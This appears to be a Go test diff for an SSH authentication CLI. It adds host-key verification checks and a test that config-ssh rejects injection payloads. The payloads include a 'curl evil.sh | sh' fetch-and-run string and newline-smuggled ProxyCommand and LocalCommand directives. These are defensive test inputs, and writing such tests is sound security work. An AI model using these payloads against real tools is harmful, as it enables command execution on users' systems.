@@ -5,12 +5,15 @@ package main
 import (
 	"bytes"
 	"context"
+	"crypto/ed25519"
+	"crypto/rand"
 	"fmt"
 	"io"
 	"net"
 	"net/http"
 	"net/http/httptest"
 	"net/url"
+	"os"
 	"path/filepath"
 	"strconv"
 	"strings"
@@ -37,7 +40,7 @@ func TestCLI_StatAndPortForwardOverEntraCertSSH(t *testing.T) {
 		t.Fatalf("unexpected stat output:\n%s", statOut.String())
 	}
 
-	// 2. Test `che-ssh-auth port-forward` through a live Entra-cert che-agent SSH server
+	// 2. Test `che-ssh-auth port-forward` through a live Entra-cert che-agent SSH server with real known_hosts verification
 	backend := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
 		fmt.Fprint(w, "FORWARDED_PONG")
 	}))
@@ -90,7 +93,28 @@ func TestCLI_StatAndPortForwardOverEntraCertSSH(t *testing.T) {
 	}()
 	sshHost, sshPort, _ := net.SplitHostPort(boundAddr.String())
 
-	// Pick a free local port
+	// 2a. Verify MITM / untrusted host key is REJECTED when known_hosts has a different key!
+	_, roguePriv, _ := ed25519.GenerateKey(rand.Reader)
+	rogueSigner, _ := ssh.NewSignerFromKey(roguePriv)
+	badKnownHosts := filepath.Join(tmpDir, "bad_known_hosts")
+	_ = os.WriteFile(badKnownHosts, []byte(fmt.Sprintf("%s %s", sshHost, ssh.MarshalAuthorizedKey(rogueSigner.PublicKey()))), 0o600)
+
+	var badOut, badErr bytes.Buffer
+	if err := runPortForwardContext(context.Background(), []string{
+		"--host", sshHost,
+		"--port", sshPort,
+		"--user", "dev",
+		"--key", keyPath,
+		"--known-hosts", badKnownHosts,
+		"-L", "0:127.0.0.1:80",
+	}, &badOut, &badErr); err == nil || !strings.Contains(err.Error(), "host key verification failed") {
+		t.Fatalf("expected untrusted host key rejection, got err=%v", err)
+	}
+
+	// 2b. Pin authentic host key in known_hosts -> port-forward succeeds!
+	knownHosts := filepath.Join(tmpDir, "known_hosts")
+	_ = os.WriteFile(knownHosts, []byte(fmt.Sprintf("[%s]:%s %s", sshHost, sshPort, ssh.MarshalAuthorizedKey(sshSrv.HostPublicKey()))), 0o600)
+
 	probeLn, err := net.Listen("tcp", "127.0.0.1:0")
 	if err != nil {
 		t.Fatalf("pick free port: %v", err)
@@ -108,11 +132,11 @@ func TestCLI_StatAndPortForwardOverEntraCertSSH(t *testing.T) {
 			"--port", sshPort,
 			"--user", "dev",
 			"--key", keyPath,
+			"--known-hosts", knownHosts,
 			"-L", fmt.Sprintf("%d:%s:%s", localPort, bu.Hostname(), bu.Port()),
 		}, &pfOut, &pfErr)
 	}()
 
-	// Poll the forwarded local port until backend replies
 	var body string
 	for i := 0; i < 40; i++ {
 		resp, err := http.Get("http://127.0.0.1:" + strconv.Itoa(localPort))
@@ -130,5 +154,26 @@ func TestCLI_StatAndPortForwardOverEntraCertSSH(t *testing.T) {
 	}
 	if body != "FORWARDED_PONG" {
 		t.Fatalf("expected FORWARDED_PONG through SSH port-forward, got %q (stdout=%s stderr=%s)", body, pfOut.String(), pfErr.String())
+	}
+}
+
+func TestCLI_ConfigSSHRejectsInjectionPayloads(t *testing.T) {
+	tmpDir := t.TempDir()
+	keyPath := filepath.Join(tmpDir, "che_ed25519")
+	_, _ = ensureEd25519Keypair(keyPath)
+	cfgPath := filepath.Join(tmpDir, "config")
+
+	badCases := [][]string{
+		{"config-ssh", "--wildcard", "--lifecycle-url", "https://che.corp; curl evil.sh | sh", "--key", keyPath, "--ssh-config", cfgPath},
+		{"config-ssh", "--wildcard", "--lifecycle-url", "https://che.corp\n  ProxyCommand evil", "--key", keyPath, "--ssh-config", cfgPath},
+		{"config-ssh", "--workspace", "ws1", "--host", "10.0.0.5", "--user", "dev\n  LocalCommand evil", "--key", keyPath, "--ssh-config", cfgPath},
+		{"config-ssh", "--workspace", "ws1", "--host", "10.0.0.5", "--strict-host-key-checking", "no", "--key", keyPath, "--ssh-config", cfgPath},
+		{"config-ssh", "--workspace", "ws1", "--host", "10.0.0.5", "--strict-host-key-checking", "yes\n  ProxyCommand evil", "--key", keyPath, "--ssh-config", cfgPath},
+	}
+	for _, args := range badCases {
+		var out, errBuf bytes.Buffer
+		if err := run(args, &out, &errBuf); err == nil {
+			t.Fatalf("expected injection payload %v to be rejected", args)
+		}
 	}
 }
